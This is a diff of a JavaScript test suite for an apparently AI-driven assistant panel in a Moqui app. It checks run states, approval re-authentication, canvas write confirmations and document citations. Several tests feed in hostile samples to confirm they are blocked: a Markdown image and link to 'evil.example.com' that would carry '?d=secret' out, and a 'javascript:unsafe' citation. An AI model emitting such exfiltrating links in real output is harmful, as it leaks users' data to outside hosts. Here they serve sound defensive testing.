@@ -208,7 +208,15 @@ test("a user-only failed run shows its reason and terminal turn answers refresh 
     const rows = assist.threadRows(reopened);
     assert.deepEqual(rows.map(row => row.kind), ["user", "done"]);
     assert.deepEqual([rows[1].failed, rows[1].errorText, rows[1].runId], [true, reason, "R-failed"]);
-    assert.match(assist.components["m-assist-thread"].template, /v-if="row.failed"[^>]*data-assist-action="retry"/);
+    assert.match(assist.components["m-assist-thread"].template, /v-if="row.failed && !row.woken"[^>]*data-assist-action="retry"/);
+
+    // a turn that a change began says so, and has no message to send again
+    const begun = assist.emptyState();
+    assist.snapshot(begun, {conversation: {conversationId: "C-woken"}, runs: [{runId: "R-woken", state: "TASK_STATE_FAILED", errorText: reason, woken: true}],
+        items: [{messageId: "A-woken", role: "assistant", runId: "R-woken", parts: [{kind: "text", text: "One moment"}, {kind: "text", text: "It failed"}]}]}, ctx);
+    const wokenRows = assist.threadRows(begun);
+    assert.deepEqual(wokenRows.map(row => row.kind), ["note", "text", "text", "done"]);
+    assert.deepEqual([wokenRows[0].text, wokenRows[3].woken], [assist.labels.wokenByWatch, true]);
 
     for (const [state, completed] of [["TASK_STATE_CANCELED", false], ["TASK_STATE_COMPLETED", true]]) {
         const ended = assist.emptyState();
@@ -264,10 +272,17 @@ test("card lifecycles: an approval requested and decided, a question asked and a
     // a run that waits for a command goes on by itself: its stream stays open, and its last line comes meanwhile
     assert.deepEqual(next("run.state", { state: "TASK_STATE_INPUT_REQUIRED", pauseKind: "AgpsWait", pauseRef: "s1:40@1" }), []);
     assert.equal(state.status, assist.labels.waitingCommand);
+    // as one that waits for a change to something it watches
+    assert.deepEqual(next("run.state", { state: "TASK_STATE_INPUT_REQUIRED", pauseKind: "AgpsWatch", pauseRef: "watch@1" }), []);
+    assert.equal(state.status, assist.labels.waitingWatch);
     assist.apply(state, "R1", { seq: null, type: "tool.output", payload: { toolCallId: "T1", line: "Compiling moqui" } }, ctx);
     assert.equal(state.output.T1, "Compiling moqui");
     next("run.state", { state: "TASK_STATE_WORKING" });
+    // the model that judges the call loads first
+    const loading = (is) => { assist.apply(state, "R1", { seq: null, type: "auto.loading", payload: { toolCallId: "T1", loading: is } }, ctx); return state.status; };
+    assert.deepEqual([loading(true), loading(false) === assist.labels.judgeLoading, loading(true)], [assist.labels.judgeLoading, false, assist.labels.judgeLoading]);
     next("tool.result", { toolCallId: "T1", name: "screen", status: "done", text: "saved" });
+    assert.notEqual(state.status, assist.labels.judgeLoading);
     assert.equal(assist.stepOf(state, "T1").status, "done");
     // a decision with no status comes from its kind
     next("approval.requested", { approvalId: "AP2", toolCallId: "T2", summary: "Delete" });
@@ -552,6 +567,22 @@ test("an external link that carries data shows its whole address and asks before
     assert.equal(assist.hostOf("https://user:pass@evil.example.com:8443/"), "evil.example.com");
 });
 
+test("a canvas's write is confirmed with its path and values, and with the characters nobody sees where there are any", async () => {
+    const before = moqui.webrootVue;
+    const opened = [];
+    const answer = { onOk: (then) => { then(); return answer; }, onCancel: () => answer, onDismiss: () => answer };
+    moqui.webrootVue = { $q: { dialog: (options) => { opened.push(options.message); return answer; } } };
+    try {
+        const confirm = { method: "post", path: "/apps/x/save", transition: "save", parameters: { note: "Pay <b>" } };
+        assert.equal(await assist.confirmCanvasWrite(confirm), true);
+        assert.match(opened[0], /POST \/apps\/x\/save/);
+        assert.match(opened[0], /Pay &lt;b&gt;/);
+        assert.doesNotMatch(opened[0], /data-assist-canvas-confirm-hidden/);
+        await assist.confirmCanvasWrite({ ...confirm, hidden: { count: 2, names: "zero width space" } });
+        assert.match(opened[1], /data-assist-canvas-confirm-hidden>[^<]*2[^<]*: zero width space</);
+    } finally { moqui.webrootVue = before; }
+});
+
 test("a canvas's Markdown is strict: no image of any kind, no external link, only checked app paths", () => {
     const html = assist.renderMarkdown(marked, [
         "![p](https://evil.example.com/p?d=secret) ![local](/apps/static/logo.png) [docs](https://evil.example.com/?d=x) [Orders](/qapps/Orders)",
@@ -679,6 +710,19 @@ test("Turns allowed: the General choice is posted as kind turns, Default as empt
     }
 });
 
+// the server refuses one that wants a recent sign-in, and moqui.request asks for it and sends the call once more
+test("a decision and Allow once ask for a recent sign-in the server wants; another call does not", async () => {
+    const original = moqui.request;
+    const sent = [];
+    moqui.request = (url, options) => { sent.push([url.split("/").pop(), !!options.reauth]); return Promise.resolve({ json: {} }); };
+    try {
+        for (const name of ["decide", "allowOnce", "message"]) await assist.call(name, {}, "POST");
+    } finally {
+        moqui.request = original;
+    }
+    assert.deepEqual(sent, [["decide", true], ["allowOnce", true], ["message", false]]);
+});
+
 test("an Approve that acts in the page first: the terminal open opens the shell here and approves with its sessionId; a refusal shows and decides nothing", async () => {
     const approve = assist.components["m-assist-card"].methods.approve;
     const before = { decide: assist.decide, terminal: moqui.terminal };
@@ -736,8 +780,8 @@ test("the shell's hooks: the palette's Ask row and record rows, the form answers
     const told = [];
     const off = moqui.onFormAnswer((answer) => told.push([answer.form.me, answer.ok, answer.json]));
     const comp = qvt.components["m-form"];
-    const make = (me) => ({ me, $root: { setUrl() {}, hideContainer() {}, reloadContainer() {} }, submitHideId: null, submitReloadId: null, submitMessage: "Saved",
-        mSubmitHide: null, fields: {}, $emit() {} });
+    const make = (me) => ({ me, staysAfter: comp.methods.staysAfter, $root: { setUrl() {}, hideContainer() {}, reloadContainer() {} }, submitHideId: null, submitReloadId: null, submitMessage: "Saved",
+        mSubmitHide: null, fields: {}, focusRefused() {}, $emit() {} });
     const saved = make(1);
     comp.methods.handleResponse.call(saved, { messageInfos: ["ok"] });
     comp.methods.handleResponse.call(saved, { messageInfos: ["again"] });
@@ -1316,5 +1360,46 @@ test("the canvas's modes: Wide lets the drawer reach 45% of the window, the Canv
         assert.deepEqual([s.open, s.canvasPage], [false, true], "Open in page");
     } finally {
         Object.assign(s, saved);
+    }
+});
+
+test("linked documents stay separate from uploaded files, including retries, and only receipts link", () => {
+    const source = { kind: "drive", driveId: "personal", path: "prices.xlsx" };
+    const state = assist.emptyState();
+    assist.addOutgoing(state, "m-doc", "compare", [{ fileName: "invoice.pdf", attachmentId: "1" }, { fileName: "prices.xlsx", document: source }]);
+    const item = state.items[0];
+    assert.deepEqual(item.attachmentIds, ["1"]);
+    assert.deepEqual(item.documents, [source]);
+    const turn = assist.turnParams({ text: "compare", attachments: item.attachmentIds, documents: item.documents });
+    assert.equal(assist.callParams(turn).documents, JSON.stringify([source]));
+    const row = { kind: "step", toolCallId: "c", name: "document_read", arguments: '{"ref":"D2"}', result: JSON.stringify({ callId: "c", documentRef: "D2",
+        citations: [{ cite: "D2.a.0.0", at: { cells: "B2:B3" } }, { cite: "javascript:unsafe", at: {} }] }) };
+    assert.deepEqual(assist.documentCitations(row).map((c) => c.label), ["D2 · cells B2:B3"]);
+    assert.deepEqual(assist.documentCitations(Object.assign({}, row, { kind: "text" })), []);
+    assert.deepEqual(assist.documentCitations(Object.assign({}, row, { toolCallId: "other" })), []);
+    assert.deepEqual(assist.documentCitations({ ...row, name: "data" }), []);
+    assert.deepEqual(assist.documentCitations({ ...row, arguments: '{"ref":"D3"}' }), []);
+    const lazy = { ...row, name: "run_tool", arguments: { name: "document_search", parameters: { ref: "D2" } } };
+    assert.equal(assist.documentCitations(lazy).length, 1);
+    assert.equal(assist.documentCitations({ ...lazy, arguments: { name: " document_read ", parameters: '{"ref":"D2"}' } }).length, 1);
+    assert.deepEqual(assist.documentCitations({ ...lazy, arguments: { name: "other", parameters: { ref: "D2" } } }), []);
+    assert.equal(assist.documentUrl({ kind: "unknown", url: "https://example.org" }), null);
+});
+
+test("a screen opt-out covers document selection even when a menu has focus outside the screen", () => {
+    const before = assist.state;
+    const screen = document.createElement("div");
+    screen.setAttribute("data-ai-opt-out", "screen");
+    document.body.appendChild(screen);
+    try {
+        assist.state = { available: true, bootstrap: { features: { documents: true } }, off: {}, attachments: [] };
+        assert.equal(assist.featureOn("documents"), false);
+        assert.equal(assist.addDocument({ kind: "drive", driveId: "private", path: "file" }), false);
+        assert.equal(assist.state.attachments.length, 0);
+        screen.remove();
+        assert.equal(assist.featureOn("documents"), true);
+    } finally {
+        screen.remove();
+        assist.state = before;
     }
 });
